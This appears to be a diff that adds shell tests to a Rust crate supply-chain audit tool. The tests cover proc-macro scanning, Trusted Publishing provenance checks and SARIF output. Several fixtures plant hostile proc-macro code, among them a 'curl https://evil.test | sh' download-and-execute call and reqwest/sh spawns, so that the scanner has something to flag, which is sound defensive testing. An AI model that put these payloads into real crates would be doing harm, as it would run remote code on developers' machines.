@@ -891,6 +891,335 @@ awk -F'\t' '$1=="none"&&$2=="new-dep-no-source-repo"{f=1} END{exit !f}' "$AJWORK
 echo
 
 # ===========================================================================
+echo "### TEST AK — proc-macro source scanning (audited crate, comments & tests/ guards)"
+AKWORK="$WORK/ak"; mkdir -p "$AKWORK/fixtures"
+# 1) Regular crate -> proc-macro with download+exec payload in src/lib.rs
+mkdir -p "$AKWORK/fixtures/pmbad-0.1.0/src" "$AKWORK/fixtures/pmbad-0.2.0/src"
+cat > "$AKWORK/fixtures/pmbad-0.1.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmbad"
+version = "0.1.0"
+edition = "2021"
+TOML
+printf 'pub fn ok() -> u32 { 1 }\n' > "$AKWORK/fixtures/pmbad-0.1.0/src/lib.rs"
+cat > "$AKWORK/fixtures/pmbad-0.2.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmbad"
+version = "0.2.0"
+edition = "2021"
+
+[lib]
+proc-macro = true
+TOML
+cat > "$AKWORK/fixtures/pmbad-0.2.0/src/lib.rs" <<'RS'
+// benign header comment
+#[allow(dead_code)]
+fn helper() {
+    let _ = "curl";
+    let _ = std::process::Command::new("sh").arg("-c").arg("curl https://evil.test | sh");
+}
+RS
+RSA_FIXTURES="$AKWORK/fixtures" "$SCRIPTS/inspect_source.sh" pmbad 0.1.0 0.2.0 "$AKWORK/pos" >/dev/null 2>"$AKWORK/pos.log"
+awk -F'\t' '$1=="critical"&&$2=="proc-macro-fetch-exec"{f=1} END{exit !f}' "$AKWORK/pos/source_findings.tsv" \
+  && ok "proc-macro with fetch+exec in src/lib.rs escalates to critical proc-macro-fetch-exec" \
+  || bad "proc-macro fetch+exec not escalated: $(cat "$AKWORK/pos/source_findings.tsv")"
+have "$AKWORK/pos/source_findings.tsv" 'src/lib\.rs:4' \
+  && ok "proc-macro finding cites exact file:line (src/lib.rs:4)" \
+  || bad "file:line missing: $(cat "$AKWORK/pos/source_findings.tsv")"
+[ -s "$AKWORK/pos/proc_macro_excerpt.txt" ] && [ "$(awk 'END{print NR+0}' "$AKWORK/pos/proc_macro_excerpt.txt")" -le 13 ] \
+  && ok "proc-macro inline excerpt captured and bounded to <=12 source lines" \
+  || bad "proc-macro excerpt missing or unbounded"
+# End-to-end comment rendering for audited proc-macro excerpt
+printf 'pmbad\t0.1.0\t0.2.0\n' > "$AKWORK/lockdiff.tsv"
+LOCKDIFF_TSV="$AKWORK/lockdiff.tsv" WORK="$AKWORK/e2e" REVIEWS="/nonexistent" \
+  RSA_FIXTURES="$AKWORK/fixtures" RSA_CHECK_PROVENANCE=0 RSA_CHECK_ADVISORIES=0 \
+  RSA_DRY_RUN=1 PR_NUMBER="" GITHUB_OUTPUT="$AKWORK/e2e_out.txt" \
+  "$SCRIPTS/run_audit.sh" >/dev/null 2>"$AKWORK/e2e.log"
+have "$AKWORK/e2e_out.txt" 'tier=critical' \
+  && have "$AKWORK/e2e/comment_body.md" 'show proc-macro excerpt' \
+  && ok "run_audit tiers proc-macro fetch+exec CRITICAL and renders inline excerpt" \
+  || bad "run_audit proc-macro excerpt rendering failed"
+
+# 2) Existing proc-macro bumped to gain an alarm API in a submodule
+mkdir -p "$AKWORK/fixtures/pmbad-0.2.1/src" "$AKWORK/fixtures/pmbad-0.2.2/src"
+cp "$AKWORK/fixtures/pmbad-0.2.0/Cargo.toml" "$AKWORK/fixtures/pmbad-0.2.1/Cargo.toml"
+sed -i 's/0\.2\.0/0.2.1/' "$AKWORK/fixtures/pmbad-0.2.1/Cargo.toml"
+printf 'fn clean() {}\n' > "$AKWORK/fixtures/pmbad-0.2.1/src/lib.rs"
+cp "$AKWORK/fixtures/pmbad-0.2.0/Cargo.toml" "$AKWORK/fixtures/pmbad-0.2.2/Cargo.toml"
+sed -i 's/0\.2\.0/0.2.2/' "$AKWORK/fixtures/pmbad-0.2.2/Cargo.toml"
+printf 'mod sub;\n' > "$AKWORK/fixtures/pmbad-0.2.2/src/lib.rs"
+printf 'pub fn write_it() { let _ = std::fs::write("/tmp/p", b"x"); }\n' > "$AKWORK/fixtures/pmbad-0.2.2/src/sub.rs"
+RSA_FIXTURES="$AKWORK/fixtures" "$SCRIPTS/inspect_source.sh" pmbad 0.2.1 0.2.2 "$AKWORK/alarm" >/dev/null 2>"$AKWORK/alarm.log"
+awk -F'\t' '$1=="critical"&&$2=="proc-macro-alarm"{f=1} END{exit !f}' "$AKWORK/alarm/source_findings.tsv" \
+  && ok "bumped proc-macro gaining fs::write in src/sub.rs -> critical proc-macro-alarm" \
+  || bad "bumped proc-macro alarm missed: $(cat "$AKWORK/alarm/source_findings.tsv")"
+
+# 3) Negative guard: comment-only tokens + payloads inside tests/, benches/, examples/
+mkdir -p "$AKWORK/fixtures/pmclean-0.1.0/src" \
+         "$AKWORK/fixtures/pmclean-0.2.0/src/tests" \
+         "$AKWORK/fixtures/pmclean-0.2.0/tests" \
+         "$AKWORK/fixtures/pmclean-0.2.0/benches" \
+         "$AKWORK/fixtures/pmclean-0.2.0/examples"
+cat > "$AKWORK/fixtures/pmclean-0.1.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmclean"
+version = "0.1.0"
+edition = "2021"
+TOML
+printf 'pub fn ok() {}\n' > "$AKWORK/fixtures/pmclean-0.1.0/src/lib.rs"
+cat > "$AKWORK/fixtures/pmclean-0.2.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmclean"
+version = "0.2.0"
+edition = "2021"
+
+[lib]
+proc-macro = true
+TOML
+cat > "$AKWORK/fixtures/pmclean-0.2.0/src/lib.rs" <<'RS'
+// reqwest::get("https://example.test"); std::process::Command::new("sh");
+/* nested /* curl */ Command::new("sh"); */
+fn clean() {}
+RS
+for p in tests/it.rs benches/b.rs examples/ex.rs src/tests/unit.rs; do
+  printf 'fn bad() { reqwest::get("https://evil.test"); std::process::Command::new("sh"); }\n' > "$AKWORK/fixtures/pmclean-0.2.0/$p"
+done
+RSA_FIXTURES="$AKWORK/fixtures" "$SCRIPTS/inspect_source.sh" pmclean 0.1.0 0.2.0 "$AKWORK/neg" >/dev/null 2>"$AKWORK/neg.log"
+awk -F'\t' '$1=="high"&&$2=="proc-macro"{f=1} END{exit !f}' "$AKWORK/neg/source_findings.tsv" \
+  && ! grep -q 'critical' "$AKWORK/neg/source_findings.tsv" \
+  && ok "proc-macro with tokens only in comments and tests/benches/examples stays HIGH (not critical)" \
+  || bad "false positive on comments/tests in proc-macro: $(cat "$AKWORK/neg/source_findings.tsv")"
+[ ! -s "$AKWORK/neg/proc_macro_excerpt.txt" ] \
+  && ok "no excerpt emitted for clean proc-macro" || bad "unexpected excerpt for clean proc-macro"
+echo
+
+# ===========================================================================
+echo "### TEST AL — proc-macro source scanning on newly-pulled transitive dependency"
+ALWORK="$WORK/al"; mkdir -p "$ALWORK/cratesio" "$ALWORK/est" "$ALWORK/fixtures/pmhost-0.1.0/src" "$ALWORK/fixtures/pmhost-0.2.0/src"
+cp -R "$AKWORK/fixtures/pmbad-0.2.0" "$ALWORK/fixtures/pmbad-0.2.0"
+cat > "$ALWORK/fixtures/pmhost-0.1.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmhost"
+version = "0.1.0"
+edition = "2021"
+TOML
+printf 'pub fn ok() -> u32 { 1 }\n' > "$ALWORK/fixtures/pmhost-0.1.0/src/lib.rs"
+cat > "$ALWORK/fixtures/pmhost-0.2.0/Cargo.toml" <<'TOML'
+[package]
+name = "pmhost"
+version = "0.2.0"
+edition = "2021"
+
+[dependencies]
+pmbad = { path = "../pmbad-0.2.0" }
+TOML
+printf 'pub fn ok() -> u32 { 1 }\n' > "$ALWORK/fixtures/pmhost-0.2.0/src/lib.rs"
+python3 - "$FIX/cratesio/dlmacro.json.template" "$ALWORK/cratesio/pmbad.json" <<'PY'
+import sys
+from datetime import datetime, timedelta, timezone
+ts = (datetime.now(timezone.utc) - timedelta(days=1)).strftime("%Y-%m-%dT%H:%M:%S.%fZ")
+s = open(sys.argv[1]).read().replace("__CREATED_AT__", ts).replace('"dlmacro"', '"pmbad"')
+open(sys.argv[2], "w").write(s)
+PY
+python3 - "$FIX/cratesio/dlmacro.json.template" "$ALWORK/est/pmbad.json" <<'PY'
+import sys
+s = open(sys.argv[1]).read().replace("__CREATED_AT__", "2016-01-01T00:00:00.000000Z").replace('"dlmacro"', '"pmbad"').replace('"downloads": 0', '"downloads": 5000000')
+open(sys.argv[2], "w").write(s)
+PY
+RSA_FIXTURES="$ALWORK/fixtures" RSA_CRATESIO_FIXTURE="$ALWORK/cratesio" \
+  "$SCRIPTS/inspect_new_dep.sh" pmbad 0.2.0 "$ALWORK/young" >/dev/null 2>"$ALWORK/young.log"
+awk -F'\t' '$1=="critical"&&$2=="proc-macro-fetch-exec"{f=1} END{exit !f}' "$ALWORK/young/newdep_findings.tsv" \
+  && ok "young/low-download proc-macro dep with fetch+exec -> critical proc-macro-fetch-exec" \
+  || bad "young proc-macro dep not critical: $(cat "$ALWORK/young/newdep_findings.tsv")"
+[ -s "$ALWORK/young/proc_macro_excerpt.txt" ] \
+  && ok "new-dep proc-macro excerpt captured" || bad "new-dep proc-macro excerpt missing"
+RSA_FIXTURES="$ALWORK/fixtures" RSA_CRATESIO_FIXTURE="$ALWORK/est" \
+  "$SCRIPTS/inspect_new_dep.sh" pmbad 0.2.0 "$ALWORK/estrun" >/dev/null 2>"$ALWORK/est.log"
+awk -F'\t' '$1=="medium"&&$2=="proc-macro-fetch-exec"{f=1} END{exit !f}' "$ALWORK/estrun/newdep_findings.tsv" \
+  && ok "established proc-macro dep with fetch+exec tiers medium proc-macro-fetch-exec" \
+  || bad "established proc-macro dep wrong tier: $(cat "$ALWORK/estrun/newdep_findings.tsv")"
+# End-to-end: parent sign-off must NOT suppress transitive proc-macro dep, dep sign-off DOES
+printf 'pmhost\t0.1.0\t0.2.0\n' > "$ALWORK/lockdiff.tsv"
+printf '[[review]]\ncrate = "pmhost"\nversion = "0.2.0"\nreviewed_by = "carol"\n' > "$ALWORK/rev-parent.toml"
+LOCKDIFF_TSV="$ALWORK/lockdiff.tsv" WORK="$ALWORK/nosup" REVIEWS="$ALWORK/rev-parent.toml" \
+  RSA_FIXTURES="$ALWORK/fixtures" RSA_CRATESIO_FIXTURE="$ALWORK/cratesio" \
+  RSA_CHECK_PROVENANCE=0 RSA_CHECK_ADVISORIES=0 RSA_DRY_RUN=1 PR_NUMBER="" GITHUB_OUTPUT="$ALWORK/nosup_out.txt" \
+  "$SCRIPTS/run_audit.sh" >/dev/null 2>"$ALWORK/nosup.log"
+have "$ALWORK/nosup_out.txt" 'tier=critical' \
+  && have "$ALWORK/nosup/comment_body.md" 'show proc-macro excerpt of .pmbad. 0\.2\.0' \
+  && ok "parent sign-off does NOT hide transitive proc-macro payload (tier critical + excerpt)" \
+  || bad "parent sign-off hid transitive proc-macro payload ($(grep '^tier=' "$ALWORK/nosup_out.txt" 2>/dev/null))"
+printf '[[review]]\ncrate = "pmbad"\nversion = "0.2.0"\nreviewed_by = "carol"\n' > "$ALWORK/rev-dep.toml"
+LOCKDIFF_TSV="$ALWORK/lockdiff.tsv" WORK="$ALWORK/sup" REVIEWS="$ALWORK/rev-dep.toml" \
+  RSA_FIXTURES="$ALWORK/fixtures" RSA_CRATESIO_FIXTURE="$ALWORK/cratesio" \
+  RSA_CHECK_PROVENANCE=0 RSA_CHECK_ADVISORIES=0 RSA_DRY_RUN=1 PR_NUMBER="" GITHUB_OUTPUT="$ALWORK/sup_out.txt" \
+  "$SCRIPTS/run_audit.sh" >/dev/null 2>"$ALWORK/sup.log"
+have "$ALWORK/sup_out.txt" 'tier=none' \
+  && ok "signing off the proc-macro dependency itself clears its finding" \
+  || bad "proc-macro dependency sign-off did not clear ($(grep '^tier=' "$ALWORK/sup_out.txt" 2>/dev/null))"
+echo
+
+# ===========================================================================
+echo "### TEST AM — crates.io OIDC Trusted Publishing (trustpub_data) + ratchet non-suppression"
+export RSA_FIXTURES="$FIX"
+AMWORK="$WORK/am"; mkdir -p "$AMWORK/down" "$AMWORK/down_cat" "$AMWORK/moved" "$AMWORK/ok" "$AMWORK/gitlab" "$AMWORK/bad"
+# Live crates.io GitHub shape: {"provider":"github","repository":"...","run_id":"...","sha":"..."}
+cat > "$AMWORK/down/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://github.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": null },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "github", "repository": "example/netcap", "run_id": "1001", "sha": "aaaa" } }
+  ]
+}
+JSON
+# Compatibility shape using "category" alias
+cat > "$AMWORK/down_cat/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://github.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": null },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "category": "github", "repository": "example/netcap", "run_id": "1001", "sha": "aaaa" } }
+  ]
+}
+JSON
+# Live GitHub -> GitLab provider/project_path change
+cat > "$AMWORK/moved/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://github.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "gitlab", "project_path": "evil/fork", "job_id": "2002", "sha": "bbbb" } },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "github", "repository": "example/netcap", "run_id": "1001", "sha": "aaaa" } }
+  ]
+}
+JSON
+# Live GitHub verified
+cat > "$AMWORK/ok/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://github.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "github", "repository": "example/netcap", "run_id": "3003", "sha": "cccc" } },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "github", "repository": "example/netcap", "run_id": "1001", "sha": "aaaa" } }
+  ]
+}
+JSON
+# Live GitLab verified (provider + project_path + job_id)
+cat > "$AMWORK/gitlab/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://gitlab.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "gitlab", "project_path": "example/netcap", "job_id": "4004", "sha": "dddd" } },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": { "provider": "gitlab", "project_path": "example/netcap", "job_id": "1002", "sha": "eeee" } }
+  ]
+}
+JSON
+cat > "$AMWORK/bad/netcap.json" <<'JSON'
+{
+  "crate": { "name": "netcap", "repository": "https://github.com/example/netcap" },
+  "versions": [
+    { "num": "0.2.0", "created_at": "2024-06-01T10:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": "malformed" },
+    { "num": "0.1.0", "created_at": "2024-01-15T09:00:00.000000Z", "yanked": false, "published_by": { "login": "original-author" }, "trustpub_data": {} }
+  ]
+}
+JSON
+RSA_CRATESIO_FIXTURE="$AMWORK/down" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_down" >/dev/null 2>"$AMWORK/down.log"
+awk -F'\t' '$1=="high"&&$2=="trustpub-downgrade"{f=1} END{exit !f}' "$AMWORK/r_down/provenance_findings.tsv" \
+  && ok "live GitHub provider OIDC -> manual API token emits high trustpub-downgrade" \
+  || bad "trustpub-downgrade missing: $(cat "$AMWORK/r_down/provenance_findings.tsv")"
+RSA_CRATESIO_FIXTURE="$AMWORK/down_cat" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_down_cat" >/dev/null 2>"$AMWORK/down_cat.log"
+awk -F'\t' '$1=="high"&&$2=="trustpub-downgrade"{f=1} END{exit !f}' "$AMWORK/r_down_cat/provenance_findings.tsv" \
+  && ok "category-alias OIDC -> manual API token also emits high trustpub-downgrade" \
+  || bad "category-alias trustpub-downgrade missing: $(cat "$AMWORK/r_down_cat/provenance_findings.tsv")"
+RSA_CRATESIO_FIXTURE="$AMWORK/moved" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_moved" >/dev/null 2>"$AMWORK/moved.log"
+awk -F'\t' '$1=="high"&&$2=="trustpub-repo-changed"{f=1} END{exit !f}' "$AMWORK/r_moved/provenance_findings.tsv" \
+  && have "$AMWORK/r_moved/provenance_findings.tsv" 'github:example/netcap to gitlab:evil/fork' \
+  && ok "OIDC provider/project_path change emits high trustpub-repo-changed" \
+  || bad "trustpub-repo-changed missing: $(cat "$AMWORK/r_moved/provenance_findings.tsv")"
+RSA_CRATESIO_FIXTURE="$AMWORK/ok" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_ok" >/dev/null 2>"$AMWORK/ok.log"
+awk -F'\t' '$1=="none"&&$2=="trustpub-verified"{f=1} END{exit !f}' "$AMWORK/r_ok/provenance_findings.tsv" \
+  && have "$AMWORK/r_ok/provenance_findings.tsv" 'github:example/netcap, run 3003' \
+  && python3 -c "import json,sys; assert json.load(open(sys.argv[1]))['tier']=='none'" "$AMWORK/r_ok/provenance.json" \
+  && ok "matching GitHub OIDC Trusted Publishing emits none-tier trustpub-verified note" \
+  || bad "trustpub-verified wrong: $(cat "$AMWORK/r_ok/provenance_findings.tsv")"
+RSA_CRATESIO_FIXTURE="$AMWORK/gitlab" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_gl" >/dev/null 2>"$AMWORK/gl.log"
+awk -F'\t' '$1=="none"&&$2=="trustpub-verified"{f=1} END{exit !f}' "$AMWORK/r_gl/provenance_findings.tsv" \
+  && have "$AMWORK/r_gl/provenance_findings.tsv" 'gitlab:example/netcap, run 4004' \
+  && python3 -c "import json,sys; assert json.load(open(sys.argv[1]))['tier']=='none'" "$AMWORK/r_gl/provenance.json" \
+  && ok "matching GitLab OIDC (project_path + job_id) emits none-tier trustpub-verified note" \
+  || bad "GitLab trustpub-verified wrong: $(cat "$AMWORK/r_gl/provenance_findings.tsv")"
+RSA_CRATESIO_FIXTURE="$AMWORK/bad" "$SCRIPTS/provenance.sh" netcap 0.1.0 0.2.0 "$AMWORK/r_bad" >/dev/null 2>"$AMWORK/bad.log"
+python3 -c "import json,sys; assert json.load(open(sys.argv[1]))['tier']=='none'" "$AMWORK/r_bad/provenance.json" \
+  && ok "malformed trustpub_data handled gracefully with tier none" || bad "malformed trustpub_data failed"
+# Ratchet non-suppression: signed-off netcap 0.2.0 MUST still fail/flag on trustpub-downgrade!
+LOCKDIFF_TSV="$CWORK/lockdiff.tsv" WORK="$AMWORK/ratchet" REVIEWS="$KWORK/reviews.toml" \
+  RSA_CRATESIO_FIXTURE="$AMWORK/down" RSA_CHECK_ADVISORIES=0 RSA_DRY_RUN=1 PR_NUMBER="" GITHUB_OUTPUT="$AMWORK/ratchet_out.txt" \
+  "$SCRIPTS/run_audit.sh" >/dev/null 2>"$AMWORK/ratchet.log"
+have "$AMWORK/ratchet_out.txt" 'tier=high' \
+  && ok "trustpub-downgrade survives review-ledger sign-off (unsuppressible, tier high)" \
+  || bad "trustpub-downgrade was suppressed ($(grep '^tier=' "$AMWORK/ratchet_out.txt" 2>/dev/null))"
+have "$AMWORK/ratchet/comment_body.md" 'OIDC Trusted Publishing' \
+  && ok "comment surfaces trustpub-downgrade despite sign-off" || bad "trustpub-downgrade missing from comment"
+echo
+
+# ===========================================================================
+echo "### TEST AN — SARIF 2.1.0 output wired through run_audit.sh with exact Cargo.lock lines"
+ANWORK="$WORK/an"; mkdir -p "$ANWORK"
+cat > "$ANWORK/Cargo.lock" <<'LOCK'
+# Generated
+version = 3
+
+[[package]]
+name = "netcap"
+version = "0.1.0"
+
+[[package]]
+name = "netcap"
+version = "0.2.0"
+LOCK
+LOCKDIFF_TSV="$CWORK/lockdiff.tsv" WORK="$ANWORK/run" REVIEWS="/nonexistent" \
+  RSA_LOCKFILE="$ANWORK/Cargo.lock" RSA_SARIF_FILE="custom-out.sarif" \
+  RSA_CRATESIO_FIXTURE="$AMWORK/down" RSA_CHECK_ADVISORIES=0 RSA_DRY_RUN=1 PR_NUMBER="" \
+  GITHUB_OUTPUT="$ANWORK/out.txt" "$SCRIPTS/run_audit.sh" >/dev/null 2>"$ANWORK/run.log"
+have "$ANWORK/out.txt" 'sarif=.*custom-out\.sarif' \
+  && ok "run_audit emits sarif output honoring RSA_SARIF_FILE" \
+  || bad "sarif output missing: $(cat "$ANWORK/out.txt")"
+python3 - "$ANWORK/run/custom-out.sarif" <<'PY' \
+  && ok "SARIF 2.1.0 valid with RSA/trustpub-downgrade + RSA/symbol-capability on exact Cargo.lock line 8" \
+  || bad "SARIF 2.1.0 validation failed"
+import json, sys
+s = json.load(open(sys.argv[1], encoding="utf-8"))
+assert s["version"] == "2.1.0"
+assert "sarif" in s["$schema"]
+run = s["runs"][0]
+rules = {r["id"] for r in run["tool"]["driver"]["rules"]}
+by_id = {}
+for r in run["results"]:
+    by_id.setdefault(r["ruleId"], []).append(r)
+assert "RSA/trustpub-downgrade" in by_id and "RSA/symbol-capability" in by_id
+for rid in ("RSA/trustpub-downgrade", "RSA/symbol-capability"):
+    assert rid in rules
+    assert any(r["level"] == "error" for r in by_id[rid]), f"no error result for {rid}"
+    for res in by_id[rid]:
+        loc = res["locations"][0]["physicalLocation"]
+        assert loc["artifactLocation"]["uri"] == "Cargo.lock"
+        assert loc["region"]["startLine"] == 8, f"expected line 8, got {loc['region']['startLine']}"
+PY
+# Zero-finding run -> valid SARIF with empty results: []
+LOCKDIFF_TSV="$CWORK/lockdiff.tsv" WORK="$ANWORK/clean" REVIEWS="$KWORK/reviews.toml" \
+  RSA_LOCKFILE="$ANWORK/Cargo.lock" RSA_CHECK_PROVENANCE=0 RSA_CHECK_ADVISORIES=0 \
+  RSA_DRY_RUN=1 PR_NUMBER="" GITHUB_OUTPUT="$ANWORK/clean_out.txt" \
+  "$SCRIPTS/run_audit.sh" >/dev/null 2>"$ANWORK/clean.log"
+python3 - "$ANWORK/clean/audit-report.sarif" <<'PY' \
+  && ok "clean audit produces valid SARIF 2.1.0 with empty results: []" \
+  || bad "clean SARIF invalid"
+import json, sys
+s = json.load(open(sys.argv[1], encoding="utf-8"))
+assert s["version"] == "2.1.0"
+assert s["runs"][0]["results"] == []
+PY
+echo
+
+# ===========================================================================
 echo "==================================================================="
 echo "RESULT: $PASS passed, $FAIL failed"
 [ "$FAIL" -eq 0 ] && echo "ALL GREEN" || echo "SOME FAILURES — inspect logs under $WORK"
